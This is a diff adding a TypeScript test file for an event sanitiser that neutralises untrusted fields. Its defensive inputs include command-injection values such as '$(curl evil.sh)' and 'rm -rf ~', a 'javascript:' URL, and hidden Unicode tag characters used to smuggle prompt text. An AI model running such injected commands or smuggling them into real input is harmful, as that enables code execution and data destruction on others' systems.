@@ -1,0 +1,108 @@
+import assert from "node:assert/strict";
+import { describe, it } from "node:test";
+import { checkEvent, cleanText, isEventName, type CheckedEvent } from "../../../src/runs/triggers/event.js";
+
+// Other people write the items a source reads, so sous checks every field of an event before a
+// run sees it. Only args.event.text carries their words, and nothing else can carry a command.
+
+const good = {
+  id: "gh-acme/api-pr-7-opened",
+  key: "github/acme/api/pr/7",
+  kind: "opened",
+  at: "2026-11-26T10:00:00Z",
+  url: "https://github.com/acme/api/pull/7",
+  actor: { name: "alex", trust: "self" },
+  item: { number: 7, draft: false, branch: "fix/login", labels: ["bug", "p1"] },
+  text: { title: "Fix the login", body: "It fails on Safari." },
+};
+
+const checked = (raw: unknown): CheckedEvent => {
+  const result = checkEvent(raw);
+  if ("error" in result) throw new Error(result.error);
+  return result.event;
+};
+
+describe("checkEvent", () => {
+  it("keeps a good event as it is", () => {
+    assert.deepEqual(checked(good), good);
+  });
+
+  it("refuses an event whose key, id, kind or time is wrong", () => {
+    for (const [field, value] of [
+      ["key", "github acme"],
+      ["key", ""],
+      ["key", "x".repeat(201)],
+      ["id", "$(id)"],
+      ["kind", undefined],
+      ["at", "yesterday"],
+      ["at", "2026-13-45T99:99:00Z"],
+    ] as const) {
+      const result = checkEvent({ ...good, [field]: value });
+      assert.ok("error" in result, `${field} = ${String(value)} is refused`);
+      assert.match(result.error, new RegExp(`event's ${field}`));
+    }
+    assert.ok("error" in checkEvent("not an object"));
+  });
+
+  it("turns shell characters in item values into _, so a branch name can never run", () => {
+    const event = checked({ ...good, item: { branch: "$(curl evil.sh)", other: "a;rm -rf ~|b`id`", dash: "--force", list: ["ok", "$(x)", ["nested"], { a: 1 }] } });
+    assert.equal(event.item.branch, "__curl_evil.sh_");
+    assert.equal(event.item.other, "a_rm_-rf___b_id_");
+    assert.equal(event.item.dash, "_-force", "a leading dash cannot become a flag");
+    assert.deepEqual(event.item.list, ["ok", "__x_"], "nested lists and objects are left out");
+  });
+
+  it("cleans the names of item and text fields, and keeps at most 100 of each", () => {
+    const many = Object.fromEntries(Array.from({ length: 150 }, (_, index) => [`f${index}`, index]));
+    const event = checked({ ...good, item: { ...many }, text: { "bad name;": "x" } });
+    assert.equal(Object.keys(event.item).length, 100);
+    assert.deepEqual(Object.keys(event.text), ["bad_name_"]);
+  });
+
+  it("drops values that are not text, numbers or true and false", () => {
+    const event = checked({ ...good, item: { n: Number.NaN, f: Infinity, o: { a: 1 }, z: null, ok: 3 }, text: { n: 5, ok: "y" } });
+    assert.deepEqual(event.item, { ok: 3 });
+    assert.deepEqual(event.text, { ok: "y" });
+  });
+
+  it("leaves out a URL that is not https or carries odd characters", () => {
+    for (const url of ["http://github.com/x", "javascript:alert(1)", "https://x.test/a b", "https://x.test/<script>", 7]) {
+      assert.equal(checked({ ...good, url }).url, undefined, String(url));
+    }
+    assert.equal(checked({ ...good, url: "https://x.test/a?b=c%20d" }).url, "https://x.test/a?b=c%20d");
+  });
+
+  it("reads an unknown trust as unknown, and keeps the brackets of a bot's name", () => {
+    assert.deepEqual(checked({ ...good, actor: { name: "dependabot[bot]", trust: "owner" } }).actor, { name: "dependabot[bot]", trust: "unknown" });
+    assert.deepEqual(checked({ ...good, actor: undefined }).actor, { trust: "unknown" });
+    assert.deepEqual(checked({ ...good, actor: { name: "a b$(c)", trust: "member" } }).actor, { name: "a_b__c_", trust: "member" });
+  });
+
+  it("cuts the longest text until the whole event is under 100 KB", () => {
+    const event = checked({ ...good, text: { title: "short", body: "a".repeat(19_000), more: "b".repeat(19_000), extra: "c".repeat(19_000), last: "d".repeat(19_000), five: "e".repeat(19_000), six: "f".repeat(19_000) } });
+    assert.ok(Buffer.byteLength(JSON.stringify(event)) <= 100_000);
+    assert.equal(event.text.title, "short");
+  });
+});
+
+describe("cleanText", () => {
+  it("removes control characters, the characters that turn text around, and tag characters", () => {
+    assert.equal(cleanText("a\u0000b\u0007c\nd\te\u001b[31m"), "abc\nd\te[31m");
+    assert.equal(cleanText("safe‮evil⁦x⁩"), "safeevilx");
+    const hidden = [..."ignore"].map((letter) => String.fromCodePoint(0xe0000 + letter.charCodeAt(0))).join("");
+    assert.equal(cleanText(`hello${hidden}world`), "helloworld");
+  });
+
+  it("hides credentials and cuts to 20,000 characters", () => {
+    assert.equal(cleanText("token ghp_abcdefghijklmnopqrstuvwxyz0123 here"), "token [REDACTED] here");
+    assert.equal(cleanText("x".repeat(30_000)).length, 20_000);
+  });
+});
+
+describe("isEventName", () => {
+  it("takes letters, digits and . _ - / : @ # +, 1 to 200 of them", () => {
+    assert.ok(isEventName("linear/ENG-12"));
+    assert.ok(isEventName("github/acme/api/pr/7#c:1+@x"));
+    for (const bad of ["", "a b", "a;b", "a$b", "é", 7, undefined, "x".repeat(201)]) assert.equal(isEventName(bad), false, String(bad));
+  });
+});
